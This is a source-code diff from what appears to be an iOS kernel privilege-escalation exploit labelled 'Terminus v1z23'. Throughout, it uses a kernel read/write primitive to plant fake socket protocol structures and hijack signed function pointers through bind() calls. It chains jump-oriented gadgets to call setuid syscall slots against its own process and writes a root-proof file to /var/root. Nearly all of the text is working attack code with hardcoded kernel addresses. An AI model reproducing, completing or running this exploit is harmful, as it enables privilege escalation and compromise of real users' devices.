@@ -481,6 +481,7 @@ static void* P1mWorker(void* arg) {
 #include <arpa/inet.h>
 #include <netinet/in.h>
 #include <unistd.h>
+#include <errno.h>
 
 extern uint64_t KRWGetSocketPageAlias(void);
 
@@ -503,17 +504,97 @@ static uint64_t P21RtPtr(uint64_t raw, uint64_t kslide) {
     if (P21Wide(l, kslide)) return l;
     return 0;
 }
-static void P21Dump(const char* tag, uint64_t base, int n, uint64_t kslide) {
-    NSString* nstag = [NSString stringWithUTF8String:tag];
-    for (int k = 0; k < n; k++) {
-        uint64_t raw = TXMP1Read64(base + (uint64_t)k * 8);
-        uint64_t l32 = P20Low32RT(raw);
-        uint64_t sva = 0;
-        if (P21Wide(l32, kslide)) sva = l32 - kslide;
-        else if (raw >= (0xfffffff007004000ULL + kslide) && raw < (0xfffffff00c000000ULL + kslide)) sva = raw - kslide;
-        TXMP1_LOG(@"%@[%d] off=0x%x raw=%#llx l32=%#llx sva=%#llx",
-                  nstag, k, k * 8, raw, l32, sva);
+
+static int gFdSock = -1;
+static uint64_t gSockSo = 0, gOrigSopRaw = 0, gOrig228 = 0, gOrig230 = 0, gOrig18 = 0;
+static uint64_t gFakeSop = 0, gFakePru = 0, gKslide = 0, gPageAlias = 0;
+
+static void ParkForever(const char* tag, uint64_t a, uint64_t b) {
+    TXMP1_LOG(@"PARK_FOREVER tag=%s a=%#llx b=%#llx - no deinit", tag, a, b);
+    if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
+    for (;;) sleep(3600);
+}
+
+static void CheckRootState(const char* tag) {
+    uid_t r = getuid(), e = geteuid(), g = getgid();
+    TXMP1_LOG(@"CRED[%s] getuid=%d geteuid=%d getgid=%d", tag, r, e, g);
+    if (r == 0 || e == 0) {
+        const char* p = "/var/root/terminus_root_proof.txt";
+        int fd = open(p, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        TXMP1_LOG(@"ROOT_CANDIDATE[%s] open(%s) fd=%d errno=%d", tag, p, fd, fd >= 0 ? 0 : errno);
+        if (fd >= 0) {
+            const char* msg = "root proof from Terminus v1z23\n";
+            write(fd, msg, strlen(msg));
+            close(fd);
+            TXMP1_LOG(@"ROOT_PROVEN_FILE_WRITE_OK[%s] getuid=%d geteuid=%d", tag, getuid(), geteuid());
+        }
     }
+}
+
+static int RunBindOuter(uint64_t outerSlotStatic, int useDalt, uint64_t innerSlotStatic,
+                        uint64_t x0Inner, uint64_t u0, uint64_t u1, uint64_t u2, uint64_t u3,
+                        uint64_t preC30, int* outBr, uint64_t* outC30) {
+    uint64_t C = gPageAlias + 0x3000;
+    uint64_t A = gPageAlias + 0x3800;
+    uint64_t signedOuter = TXMP1Read64(outerSlotStatic + gKslide);
+    int wok = 1;
+    if (krw_kwrite64(gFakePru + 0x20, signedOuter) != KRWStatusOK) wok = 0;
+    if (krw_kwrite64(gFakeSop + 0x70, 0) != KRWStatusOK) wok = 0;
+    if (useDalt) {
+        for (int k = 0; k < 32; k++) {
+            if (krw_kwrite64(C + (uint64_t)k * 8, 0) != KRWStatusOK) { wok = 0; break; }
+        }
+        for (int k = 0; k < 22; k++) {
+            if (krw_kwrite64(A + (uint64_t)k * 8, 0) != KRWStatusOK) { wok = 0; break; }
+        }
+        if (wok) wok = (krw_kwrite64(C + 0x28, A) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(C + 0x30, preC30) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(C + 0x38, u0) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(C + 0x40, u1) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(C + 0x48, u2) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(C + 0x50, u3) == KRWStatusOK);
+        if (wok) wok = (krw_kwrite64(A + 0x10, x0Inner) == KRWStatusOK);
+        uint64_t innerSigned = TXMP1Read64(innerSlotStatic + gKslide);
+        if (wok) wok = (krw_kwrite64(A + 0x98, innerSigned) == KRWStatusOK);
+    }
+    if (wok) wok = (krw_kwrite64(gSockSo + 0x228, 0) == KRWStatusOK);
+    if (wok) wok = (krw_kwrite64(gSockSo + 0x230, gOrig230 & ~0x8ULL) == KRWStatusOK);
+    if (useDalt) {
+        if (wok) wok = (krw_kwrite64(gSockSo + 0x18, C) == KRWStatusOK);
+    }
+    if (wok) wok = (krw_kwrite64(gSockSo + 0x20, gFakeSop) == KRWStatusOK);
+    uint64_t rbSo = TXMP1Read64(gSockSo + 0x20);
+    uint64_t rb18 = TXMP1Read64(gSockSo + 0x18);
+
+    int br = -99, be = -1;
+    if (wok && rbSo == gFakeSop && rb18 == (useDalt ? C : gOrig18)) {
+        struct sockaddr_in sa;
+        memset(&sa, 0, sizeof(sa));
+        sa.sin_len = 16;
+        sa.sin_family = 0x20;
+        errno = 0;
+        br = bind(gFdSock, (struct sockaddr*)&sa, 16);
+        be = errno;
+    }
+
+    int r1 = krw_kwrite64(gSockSo + 0x20, gOrigSopRaw);
+    int r2 = krw_kwrite64(gSockSo + 0x228, gOrig228);
+    int r3 = krw_kwrite64(gSockSo + 0x230, gOrig230);
+    int r4 = 0;
+    if (useDalt) r4 = krw_kwrite64(gSockSo + 0x18, gOrig18);
+    uint64_t rbOrig = TXMP1Read64(gSockSo + 0x20);
+    uint64_t rb228 = TXMP1Read64(gSockSo + 0x228);
+    uint64_t rb230 = TXMP1Read64(gSockSo + 0x230);
+    uint64_t rb18After = TXMP1Read64(gSockSo + 0x18);
+    BOOL restored = (rbOrig == gOrigSopRaw && rb228 == gOrig228 && rb230 == gOrig230 && rb18After == gOrig18);
+    if (useDalt && r4 != KRWStatusOK) restored = NO;
+    if (r1 != KRWStatusOK || r2 != KRWStatusOK || r3 != KRWStatusOK) restored = NO;
+    if (outBr) *outBr = br;
+    if (outC30) *outC30 = TXMP1Read64(C + 0x30);
+    if (!restored || !wok) {
+        ParkForever("restore_or_wok_fail", (uint64_t)wok, (uint64_t)restored);
+    }
+    return be;
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
@@ -522,11 +603,11 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z22.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z23.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
       int dfd = open([docsDir UTF8String], O_RDONLY);
       if (dfd >= 0) { fsync(dfd); close(dfd); }
-      TXMP1_LOG(@"TXMP1 PROBE START v1z22 (Build 2 of 5: so_unlock-safe fakeSop + sa_family=0x20 4x PAC call proof)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z23 (Build 3 of 5: D_alt 0x6df674 JOP inner 0xbcad x0/uap control)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -544,116 +625,126 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       KRWInfo info = krw_info();
       uint64_t kslide = info.kernelSlide;
       uint64_t pageAlias = KRWGetSocketPageAlias();
+      gKslide = kslide; gPageAlias = pageAlias;
       TXMP1_LOG(@"krw ready info.slide=%#llx pageAlias=%#llx uid=%d euid=%d", kslide, pageAlias, getuid(), geteuid());
 
       NSString* rterr = nil;
       RCDemoResolveTarget(&rterr);
 
-      uint64_t selfProc = 0, proc_ro = 0, ucSelf = 0;
+      uint64_t selfProc = 0, proc_ro = 0, ucSelf = 0, rootProc = 0, rootUcred = 0;
       if (RCDemoResolveProcByPID(getpid(), &selfProc) && selfProc) {
           proc_ro = P20Canon39(TXMP1Read64(selfProc + 0x18));
           ucSelf = P20Canon39(TXMP1Read64(proc_ro + 0x30));
-          TXMP1_LOG(@"selfProc=%#llx proc_ro=%#llx ucSelf=%#llx proc_ro_20=%#llx uid_now=%d",
-                    selfProc, proc_ro, ucSelf, TXMP1Read64(proc_ro + 0x20), getuid());
+          TXMP1_LOG(@"selfProc=%#llx proc_ro=%#llx ucSelf=%#llx csflags24=%#llx proc_ro_20=%#llx",
+                    selfProc, proc_ro, ucSelf, TXMP1Read64(proc_ro + 0x24), TXMP1Read64(proc_ro + 0x20));
+      }
+      if (RCDemoResolveProcByPID(1, &rootProc) && rootProc) {
+          uint64_t rpro = P20Canon39(TXMP1Read64(rootProc + 0x18));
+          rootUcred = P20Canon39(TXMP1Read64(rpro + 0x30));
+          TXMP1_LOG(@"rootProc=%#llx rootUcred=%#llx rootUid18=%#llx", rootProc, rootUcred, TXMP1Read64(rootUcred + 0x18));
       }
 
       int fdSock = socket(AF_INET, SOCK_STREAM, 0);
+      gFdSock = fdSock;
       uint64_t fileTable = selfProc ? P20Canon39(TXMP1Read64(selfProc + 0xf8)) : 0;
-      uint64_t sock_so = 0, sock_sop = 0, origSopRaw = 0, pruRt = 0;
+      uint64_t sock_sop = 0, pruRt = 0;
       if (fdSock >= 0 && fileTable) {
           uint64_t fp = P20Canon39(TXMP1Read64(fileTable + (uint64_t)fdSock * 8));
           uint64_t fg = fp ? P20Canon39(TXMP1Read64(fp + 0x10)) : 0;
-          sock_so = fg ? P20Canon39(TXMP1Read64(fg + 0x38)) : 0;
-          origSopRaw = sock_so ? TXMP1Read64(sock_so + 0x20) : 0;
-          sock_sop = P21RtPtr(origSopRaw, kslide);
+          gSockSo = fg ? P20Canon39(TXMP1Read64(fg + 0x38)) : 0;
+          gOrigSopRaw = gSockSo ? TXMP1Read64(gSockSo + 0x20) : 0;
+          sock_sop = P21RtPtr(gOrigSopRaw, kslide);
           pruRt = sock_sop ? P21RtPtr(TXMP1Read64(sock_sop + 0x48), kslide) : 0;
-          TXMP1_LOG(@"SO_META so=%#llx origSopRaw=%#llx sock_sop=%#llx static_sop=%#llx pruRt=%#llx static_pru=%#llx",
-                    sock_so, origSopRaw, sock_sop, sock_sop - kslide, pruRt, pruRt - kslide);
+      }
+      TXMP1_LOG(@"SO_META so=%#llx origSopRaw=%#llx sock_sop=%#llx pruRt=%#llx", gSockSo, gOrigSopRaw, sock_sop, pruRt);
+      if (gSockSo) {
+          for (int k = 0; k < 12; k++) {
+              TXMP1_LOG(@"SO_Q[%d] off=0x%x val=%#llx", k, k*8, TXMP1Read64(gSockSo + k*8));
+          }
       }
 
-      int bmatch = 0;
-      BOOL safeToDeinit = YES;
-      if (sock_so && sock_sop && pruRt && fdSock >= 0 && pageAlias) {
-          uint64_t orig228 = TXMP1Read64(sock_so + 0x228);
-          uint64_t q230 = TXMP1Read64(sock_so + 0x230);
-          BOOL flagBit3Clear = ((q230 & 0x8ULL) == 0);
-          uint64_t fakeSop = pageAlias + 0x2000;
-          uint64_t fakePru = pageAlias + 0x2200;
+      int passCount = 0;
+      BOOL chainReady = NO;
+      if (gSockSo && sock_sop && pruRt && fdSock >= 0 && pageAlias) {
+          gOrig228 = TXMP1Read64(gSockSo + 0x228);
+          gOrig230 = TXMP1Read64(gSockSo + 0x230);
+          gOrig18 = TXMP1Read64(gSockSo + 0x18);
+          gFakeSop = pageAlias + 0x2000;
+          gFakePru = pageAlias + 0x2200;
           BOOL wok = YES;
           uint64_t buf[32];
           if (TXMP1Read(sock_sop, buf, 24 * 8)) {
               for (int k = 0; k < 24; k++) {
-                  if (krw_kwrite64(fakeSop + (uint64_t)k * 8, buf[k]) != KRWStatusOK) { wok = NO; break; }
+                  if (krw_kwrite64(gFakeSop + (uint64_t)k * 8, buf[k]) != KRWStatusOK) { wok = NO; break; }
               }
           } else wok = NO;
           if (wok && TXMP1Read(pruRt, buf, 32 * 8)) {
               for (int k = 0; k < 32; k++) {
-                  if (krw_kwrite64(fakePru + (uint64_t)k * 8, buf[k]) != KRWStatusOK) { wok = NO; break; }
+                  if (krw_kwrite64(gFakePru + (uint64_t)k * 8, buf[k]) != KRWStatusOK) { wok = NO; break; }
               }
           } else wok = NO;
-          if (wok) wok = (krw_kwrite64(fakeSop + 0x48, fakePru) == KRWStatusOK);
-          if (wok) wok = (krw_kwrite64(fakeSop + 0x60, 0) == KRWStatusOK);
-          if (wok) wok = (krw_kwrite64(fakeSop + 0x68, 0) == KRWStatusOK);
-          // Keep fakeSop+0x10 (domain pointer) copied verbatim from real sop
-          TXMP1_LOG(@"STAGE_B setup wok=%d flagBit3Clear=%d orig228=%#llx fakeSop=%#llx fakePru=%#llx",
-                    wok ? 1 : 0, flagBit3Clear ? 1 : 0, orig228, fakeSop, fakePru);
+          if (wok) wok = (krw_kwrite64(gFakeSop + 0x48, gFakePru) == KRWStatusOK);
+          if (wok) wok = (krw_kwrite64(gFakeSop + 0x60, 0) == KRWStatusOK);
+          if (wok) wok = (krw_kwrite64(gFakeSop + 0x68, 0) == KRWStatusOK);
+          if (wok) wok = (krw_kwrite64(gFakeSop + 0x70, 0) == KRWStatusOK);
+          TXMP1_LOG(@"SETUP wok=%d orig228=%#llx orig230=%#llx orig18=%#llx", wok, gOrig228, gOrig230, gOrig18);
 
-          uint64_t slots[4] = {0xfffffff0080c9078ULL, 0xfffffff007c15498ULL, 0xfffffff007c15bd0ULL, 0xfffffff007c16350ULL};
-          int expects[4] = {0xc02d, 0x4e, 0x2d, 0x66};
-          for (int i = 0; i < 4; i++) {
-              if (!wok || !flagBit3Clear) break;
-              uint64_t slotRt = slots[i] + kslide;
-              uint64_t signedEntry = TXMP1Read64(slotRt);
-              int rwFake = krw_kwrite64(fakePru + 0x20, signedEntry);
-              int rw228 = krw_kwrite64(sock_so + 0x228, 0);
-              int rwSo = krw_kwrite64(sock_so + 0x20, fakeSop);
-              uint64_t rbSo = TXMP1Read64(sock_so + 0x20);
-              uint64_t rb228 = TXMP1Read64(sock_so + 0x228);
-              int br = -99, be = -1;
-              if (rwFake == KRWStatusOK && rwSo == KRWStatusOK && rbSo == fakeSop && rb228 == 0) {
-                  struct sockaddr_in sa;
-                  memset(&sa, 0, sizeof(sa));
-                  sa.sin_len = 16;
-                  sa.sin_family = 0x20; // AF_SYSTEM-ish marker: bind skips 0xaa13464 pre-hook and jumps to sobind
-                  sa.sin_port = 0;
-                  sa.sin_addr.s_addr = 0;
-                  errno = 0;
-                  br = bind(fdSock, (struct sockaddr*)&sa, 16);
-                  be = errno;
-              }
-              int rwRestSo = krw_kwrite64(sock_so + 0x20, origSopRaw);
-              int rwRest228 = krw_kwrite64(sock_so + 0x228, orig228);
-              uint64_t rbOrig = TXMP1Read64(sock_so + 0x20);
-              uint64_t rbOrig228 = TXMP1Read64(sock_so + 0x228);
-              BOOL restored = (rbOrig == origSopRaw && rbOrig228 == orig228);
-              BOOL m = (be == expects[i]) && (br == -1 || be == expects[i]);
-              // also log raw br so we see whether errno or return carries w0
-              if (be == expects[i]) m = YES;
-              if (m) bmatch++;
-              TXMP1_LOG(@"B2[%d] slot=%#llx expected=%#x br=%d errno=%d (0x%x) MATCH=%d restored=%d rwFake=%d rwSo=%d rw228=%d rwRestSo=%d rwRest228=%d",
-                        i, slotRt, expects[i], br, be, be, m ? 1 : 0, restored ? 1 : 0, rwFake, rwSo, rw228, rwRestSo, rwRest228);
-              if (!restored) {
-                  safeToDeinit = NO;
-                  TXMP1_LOG(@"STAGE_B RESTORE FAILED - parking forever without deinit");
-                  if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
-                  for (;;) sleep(3600);
+          int br = -99;
+          if (wok) {
+              int be = RunBindOuter(0xfffffff0080c9078ULL, 0, 0, 0, 0, 0, 0, 0, 0, &br, NULL);
+              TXMP1_LOG(@"B0 direct F_test br=%d errno=%#x (expect 0xc02d)", br, be);
+              if (be == 0xc02d) passCount++;
+          }
+          if (wok && passCount >= 1) {
+              int be1 = RunBindOuter(0xfffffff00acf55a8ULL, 1, 0xfffffff0080c9078ULL,
+                                     0x1122334455667788ULL, 0, 0, 0, 0, 0, &br, NULL);
+              TXMP1_LOG(@"C1 D_alt inner F_test br=%d errno=%#x (expect 0xc02d)", br, be1);
+              if (be1 == 0xc02d) { passCount++; chainReady = YES; }
+          }
+          if (wok && chainReady) {
+              uint64_t c30 = 0;
+              int be2 = RunBindOuter(0xfffffff00acf55a8ULL, 1, 0xfffffff007e0d3f8ULL,
+                                     0xCAFEBABEDEADBEEFULL, 0, 0, 0, 0, 0xdeadbeefULL, &br, &c30);
+              TXMP1_LOG(@"C2 D_alt inner str0xf2_to_x2 br=%d errno=%#x (expect 0) C30_after=%#llx (expect low32=0xf2)", br, be2, c30);
+              if ((c30 & 0xffffffffULL) == 0xf2) passCount++;
+
+              // D0 baseline direct libc setuid(0) errno
+              errno = 0;
+              int sr0 = setuid(0);
+              TXMP1_LOG(@"D0 baseline libc setuid(0) ret=%d errno=%d uid=%d euid=%d", sr0, errno, getuid(), geteuid());
+              CheckRootState("baseline_after_setuid0");
+
+              // D1: setuid (sysent 23) via D_alt with x0=selfProc, uap[0]=0
+              uint64_t setuidSlots[6] = {
+                  0xfffffff007c15600ULL, // 23 setuid
+                  0xfffffff007c15fa8ULL, // 126
+                  0xfffffff007c15fc0ULL, // 127
+                  0xfffffff007c164d0ULL, // 181
+                  0xfffffff007c164e8ULL, // 182
+                  0xfffffff007c16500ULL  // 183
+              };
+              for (int i = 0; i < 6; i++) {
+                  int beD = RunBindOuter(0xfffffff00acf55a8ULL, 1, setuidSlots[i],
+                                         selfProc, 0, 0, 0, 0, 0, &br, NULL);
+                  TXMP1_LOG(@"D_syscall[%d] slot=%#llx br=%d errno=%#x getuid=%d geteuid=%d",
+                            i, setuidSlots[i], br, beD, getuid(), geteuid());
+                  char lbl[32]; snprintf(lbl, sizeof(lbl), "d_sys_%d", i);
+                  CheckRootState(lbl);
               }
           }
       } else {
-          TXMP1_LOG(@"STAGE_B skipped precheck sock_so=%#llx sock_sop=%#llx pruRt=%#llx", sock_so, sock_sop, pruRt);
+          TXMP1_LOG(@"SETUP skipped precheck");
       }
 
-      if (fdSock >= 0) close(fdSock);
-
+      if (gFdSock >= 0) close(gFdSock);
       if (krw_duo_worker_io_quarantined()) {
-          TXMP1_LOG(@"worker IO quarantined - parking without deinit");
-          if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
-          for (;;) sleep(3600);
+          ParkForever("quarantined_at_end", 0, 0);
       }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z22 complete bmatch=%d/4 safe=%d uid=%d",
-                ds, bmatch, safeToDeinit ? 1 : 0, getuid());
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z23 complete passCount=%d uid=%d euid=%d",
+                ds, passCount, getuid(), geteuid());
+      CheckRootState("after_krw_deinit");
       if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
-      finish(ds == KRWStatusOK && bmatch == 4);
+      finish(ds == KRWStatusOK && passCount >= 2);
     });
 }
